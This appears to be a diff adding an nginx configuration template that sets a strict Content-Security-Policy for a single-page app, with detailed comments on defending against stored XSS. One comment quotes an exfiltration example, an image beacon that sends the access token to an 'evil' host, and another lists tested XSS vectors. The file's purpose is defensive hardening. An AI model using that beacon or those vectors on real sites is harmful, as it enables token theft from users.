@@ -1,0 +1,134 @@
+# nginx config for the built SPA (copied into the runtime image by Dockerfile).
+#
+# TEMPLATE: this file lands in /etc/nginx/templates/ and the stock nginx
+# entrypoint runs `envsubst` over it at container start, writing the result to
+# /etc/nginx/conf.d/default.conf. Only ${CSP_*} placeholders are substituted
+# (Dockerfile sets NGINX_ENVSUBST_FILTER=^CSP_), so nginx's own $csp / $uri /
+# $host survive untouched. Adding a new placeholder means naming it CSP_*.
+#
+# Kept as a real file rather than a printf heredoc in the Dockerfile so the
+# Content-Security-Policy below is reviewable and diffable.
+server {
+    listen 3000;
+    server_name _;
+    root /usr/share/nginx/html;
+    index index.html;
+
+    # ---------------------------------------------------------------------
+    # Content-Security-Policy
+    #
+    # This is the app's main defence against XSS, not a nice-to-have: stored
+    # rich text (requisition `remarks`) is authored by users, stored verbatim
+    # by the API and rendered as HTML. Even with the frontend sanitising it,
+    # CSP is the backstop, and it is what stops an injected payload reaching
+    # the access token (which lives in localStorage) or phoning home.
+    #
+    # Verified in a browser: `script-src 'self' 'unsafe-eval'` blocks every
+    # working vector (`<img onerror>`, `<details ontoggle>`,
+    # `<input autofocus onfocus>`, `<iframe srcdoc>`). Inline event handlers
+    # need 'unsafe-inline', so omitting THAT is what does the work -
+    # 'unsafe-eval' does not weaken it.
+    #
+    # 'unsafe-eval' IS required: pdfmake, jodit and xlsx all ship
+    # `new Function`. Do not try to drop it without re-testing PDF and Excel
+    # export.
+    #
+    # BLOCKING an injection is only half the job - the other half is denying
+    # it anywhere to SEND the token. That means every fetch/XHR/websocket
+    # destination (connect-src) AND every URL a beacon could be smuggled into
+    # (img-src: `new Image().src = 'https://evil/?' + token` is a complete
+    # exfiltration channel that needs no fetch at all). Keep both lists to
+    # origins we own. A bare scheme like `https:` in either one voids the
+    # whole defence.
+    #
+    # Each directive below exists for a specific feature - removing one breaks
+    # that feature:
+    #   style-src  'unsafe-inline' - 9 chunks inject stylesheets at runtime
+    #   img-src    data:  - Jodit's insertImageAsBase64URI
+    #              blob:  - URL.createObjectURL previews
+    #              origins below - attachment/logo URLs built by getFileUrl()
+    #   object-src blob:  - <embed> PDF preview (AttachmentPreviewModal)
+    #   frame-src  powerbi - PowerBIEmbed iframe
+    #   worker-src 'self'  - firebase-messaging-sw.js (importScripts are local)
+    #   connect-src        - the API hosts, SignalR websockets, FCM
+    #
+    # ROLLOUT: if a feature breaks, switch the header name to
+    # `Content-Security-Policy-Report-Only` to keep the app working while
+    # violations still surface in the browser console, fix the directive, then
+    # switch back.
+    # ---------------------------------------------------------------------
+
+    # Origins this deployment may talk to, injected at container start.
+    #
+    # CSP_TENANT_ORIGINS defaults (in the Dockerfile) to EVERY tenant domain,
+    # so an existing deployment that sets nothing keeps working exactly as
+    # before. Each deployment SHOULD override it with only its own parent
+    # domain - shipping the full list means any visitor to /login can read
+    # every sibling tenant out of this header, which is both a recon freebie
+    # and a client-confidentiality leak. One variable, set per environment:
+    #
+    #   CSP_TENANT_ORIGINS="https://*.us-bangla.com wss://*.us-bangla.com"
+    #
+    # Two gotchas, both verified in a browser:
+    #   - `*.x.com` matches ANY subdomain depth (a.x.com AND a.b.x.com), so
+    #     one entry per parent is enough.
+    #   - `*.x.com` does NOT match the bare apex `x.com`. Every host we serve
+    #     has a subdomain, so that is fine - but a future apex deployment
+    #     would need listing explicitly.
+    # Note us-bangla.com and us-banglaleather.com are DIFFERENT parents - the
+    # first wildcard does not cover the second.
+    #
+    # CSP_INTERNAL_ORIGINS carries the RFC1918 backends (incl. SignalR
+    # sockets). Clear it ("") on any deployment whose browsers cannot actually
+    # reach those hosts - publishing internal IPs and ports hands over network
+    # topology for free. Do NOT assume that is every public deployment: the
+    # UAT hosts are public yet still reference 10.70.x for requisition/admin,
+    # so check per environment whether those calls really happen.
+    #
+    # SOURCE OF TRUTH for both lists is the .env used at BUILD time (the
+    # VITE_*_BASE_URL values Vite inlines into the bundle), not
+    # prodVariables.js - that file only supplies a per-key fallback for
+    # whatever the .env omits.
+    set $csp_tenant   "${CSP_TENANT_ORIGINS}";
+    set $csp_internal "${CSP_INTERNAL_ORIGINS}";
+
+    # Firebase Cloud Messaging. These two are the ONLY Google hosts the web
+    # SDK contacts (firebase/messaging v10: installations + registration).
+    # Do not widen to *.googleapis.com - that namespace is shared, so an
+    # attacker-controlled bucket or project would become a legal exfil
+    # target. *.firebaseio.com (Realtime Database) is deliberately absent:
+    # nothing imports firebase/database and there is no databaseURL in the
+    # config, and anyone can create a project on that domain.
+    set $csp_fcm "https://firebaseinstallations.googleapis.com https://fcmregistrations.googleapis.com";
+
+    set $csp "default-src 'self'";
+    set $csp "${csp}; script-src 'self' 'unsafe-eval'";
+    set $csp "${csp}; style-src 'self' 'unsafe-inline'";
+    # The ws:/wss: entries inside $csp_tenant / $csp_internal are inert here -
+    # an image request can never match them - so the vars are reused as-is
+    # rather than split into four.
+    set $csp "${csp}; img-src 'self' data: blob: ${csp_tenant} ${csp_internal}";
+    set $csp "${csp}; font-src 'self' data:";
+    set $csp "${csp}; object-src 'self' blob:";
+    set $csp "${csp}; frame-src 'self' blob: https://app.powerbi.com https://*.powerbi.com";
+    set $csp "${csp}; worker-src 'self' blob:";
+    set $csp "${csp}; connect-src 'self' ${csp_tenant} ${csp_internal} ${csp_fcm}";
+    set $csp "${csp}; base-uri 'self'";
+    set $csp "${csp}; form-action 'self'";
+    set $csp "${csp}; frame-ancestors 'none'";
+
+    add_header Content-Security-Policy $csp always;
+
+    # Cheap, unrelated hardening while we're setting headers.
+    add_header X-Content-Type-Options nosniff always;
+    add_header Referrer-Policy strict-origin-when-cross-origin always;
+    add_header X-Frame-Options DENY always;
+
+    # WARNING: nginx add_header directives do NOT merge across levels. Adding
+    # a single add_header inside the location block below (a Cache-Control,
+    # say) silently drops ALL FOUR headers above for that location. If you
+    # need one there, re-declare every header there too.
+    location / {
+        try_files $uri $uri/ /index.html;
+    }
+}
